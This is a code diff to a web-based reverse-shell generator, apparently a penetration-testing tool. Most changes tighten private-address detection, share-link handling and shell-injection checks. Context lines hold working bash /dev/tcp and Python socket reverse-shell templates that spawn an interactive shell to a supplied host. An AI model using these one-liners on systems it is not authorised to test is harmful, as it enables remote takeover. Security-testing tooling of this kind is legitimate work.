@@ -7,27 +7,51 @@ import { readHashParams, writeHashParams, clearHashParams, copyShareLink } from 
 // Private/reserved listener targets stay out of automatic URL/hash history
 // (same rule as ipdns.js) — explicit Copy Link may still share them.
 function isPrivateRevTarget(v) {
-  const s = String(v == null ? '' : v).trim();
+  let s = String(v == null ? '' : v).trim();
+  if (!s) return false;
+  // Strip RFC 4007 zone id ("%eth0") before checks.
+  const pct = s.indexOf('%');
+  if (pct >= 0) s = s.slice(0, pct);
   if (!s) return false;
   if (isIPv4(s)) {
     return (
       s.startsWith('10.') || s.startsWith('192.168.') || s.startsWith('127.') ||
       s.startsWith('169.254.') || /^172\.(1[6-9]|2\d|3[01])\./.test(s) || s === '0.0.0.0' ||
+      s === '255.255.255.255' || /^24[0-9]\./.test(s) || /^25[0-5]\./.test(s) ||
       /^100\.(6[4-9]|[78]\d|9\d|1[01]\d|12[0-7])\./.test(s) ||
-      s.startsWith('192.0.2.') || s.startsWith('198.51.100.') || s.startsWith('203.0.113.')
+      s.startsWith('192.0.2.') || s.startsWith('198.51.100.') || s.startsWith('203.0.113.') ||
+      /^198\.(1[89])\./.test(s) ||
+      s.startsWith('192.0.0.') || s.startsWith('192.88.99.') || s.startsWith('0.')
     );
   }
   if (isIPv6(s)) {
     const low = s.toLowerCase();
-    if (low === '::1' || low === '::') return true;
-    if (low.startsWith('fc') || low.startsWith('fd')) return true;
+    if (low === '::1' || low === '::' || low === '0:0:0:0:0:0:0:1' || low === '0::1') return true;
+    const h0 = parseInt((low.split(':')[0] || ''), 16);
+    if (Number.isFinite(h0) && h0 >= 0xfc00 && h0 <= 0xfdff) return true;
     const firstHextet = low.split(':')[0] || '';
     if (/^fe[89ab][0-9a-f]{0,2}$/i.test(firstHextet)) return true;
-    if (low.startsWith('2001:db8:')) return true;
+    if (low.startsWith('2001:db8:') || low.startsWith('2001:0db8:')) return true;
+    // Hex-form IPv4-mapped tails (::ffff:c0a8:101 etc.)
+    if (low.startsWith('::ffff:')) {
+      const hexTail = low.match(/:([0-9a-f]{1,4}):([0-9a-f]{1,4})$/);
+      if (hexTail) {
+        const n = ((parseInt(hexTail[1], 16) << 16) | parseInt(hexTail[2], 16)) >>> 0;
+        const b0 = (n >>> 24) & 255, b1 = (n >>> 16) & 255, b2 = (n >>> 8) & 255, b3 = n & 255;
+        if (isPrivateRevTarget(`${b0}.${b1}.${b2}.${b3}`)) return true;
+      }
+    }
+    // IPv4-mapped/compatible tails (::ffff:10.x, ::10.0.0.1, ...)
+    const tail = low.match(/(\d+\.\d+\.\d+\.\d+)$/);
+    if (tail && isIPv4(tail[1]) && isPrivateRevTarget(tail[1])) return true;
     return false;
   }
-  const low = s.toLowerCase();
-  return low === 'localhost' || low.endsWith('.local') || low.endsWith('.internal') || low.endsWith('.lan');
+  const low = s.toLowerCase().replace(/\.+$/, '');
+  if (low === 'localhost' || low === 'home.arpa' || low === 'invalid') return true;
+  return low === 'localhost' || low === 'home.arpa' ||
+    low.endsWith('.localhost') || low.endsWith('.local') ||
+    low.endsWith('.internal') || low.endsWith('.lan') ||
+    low.endsWith('.home.arpa') || low.endsWith('.invalid');
 }
 
 export function initRevshellTool() {
@@ -41,8 +65,14 @@ export function initRevshellTool() {
   const isIpv6Target = (ip) => isIPv6(ip);
 
   const ipv6Note = (ip) => isIpv6Target(ip)
-    ? '# NOTE: /dev/tcp is bash-only and often IPv4-only — prefer python/socat for IPv6.\n'
+    ? '# NOTE: /dev/tcp and classic one-liners are often IPv4-only — prefer python/socat (IPv6-ready) for this target.\n'
     : '';
+  // Defense-in-depth: validators already forbid whitespace/quotes/metachars, but
+  // assert again at generation time so a future validator relaxation cannot turn
+  // into shell-string injection (all templates interpolate ip/port unescaped).
+  const assertSafeShellArgs = (ip, port) => {
+    if (!/^[A-Za-z0-9.:_%-]+$/.test(ip) || !/^\d+$/.test(port)) throw new Error('Unsafe target/port');
+  };
   const rsTemplates = {
     bash: (ip, p) => `${ipv6Note(ip)}bash -i >& /dev/tcp/${ip}/${p} 0>&1`,
     python: (ip, p) => `python3 -c 'import socket,subprocess,os;af=socket.AF_INET6 if ":" in "${ip}" else socket.AF_INET;s=socket.socket(af,socket.SOCK_STREAM);s.connect(("${ip}",${p},0,0) if af==socket.AF_INET6 else ("${ip}",${p}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'`,
@@ -92,7 +122,7 @@ export function initRevshellTool() {
       if (focusEl && !quiet) focusEl.focus();
     };
     if (!ipRaw) {
-      fail('Error: Enter a target IP or hostname (e.g. 10.0.0.1). No default is assumed to avoid generating a payload for the wrong host.', $('rsIp'));
+      fail('Error: Enter a target IP or hostname (e.g. 10.0.0.1).', $('rsIp'));
       return;
     }
     if (!portRaw) {
@@ -114,10 +144,14 @@ export function initRevshellTool() {
       fail('Error: Unknown language selected.');
       return;
     }
+    try { assertSafeShellArgs(ip, port); } catch {
+      fail('Error: Invalid characters in target or port.');
+      return;
+    }
     out.textContent = tpl(ip, port);
     out.classList.remove('empty');
     // NOTE: no automatic URL sync — shared links are explicit via Copy Link.
-    // Private/lab targets are additionally never kept in the URL.
+    // Private/lab targets are never kept in the URL (Copy Link also blocks them).
     if (isPrivateRevTarget(ip)) clearHashParams();
     if (!quiet) focusResult(out);
   });
@@ -146,6 +180,15 @@ export function initRevshellTool() {
       const ip = ipEl.value.trim();
       const port = portEl.value.trim();
       if (!ip || !port) { toast('Enter target and port first'); return; }
+      if (!isValidTarget(ip)) { toast('Invalid target — fix it before sharing'); return; }
+      if (!validPort(port)) { toast('Invalid port — must be 1-65535'); return; }
+      // Private/lab targets never enter share links (same rule as ipdns).
+      if (isPrivateRevTarget(ip)) {
+        clearHashParams();
+        toast('Private targets are never included in share links');
+        await copyShareLink();
+        return;
+      }
       writeHashParams({ lang: langEl.value, ip, port });
       await copyShareLink();
     });
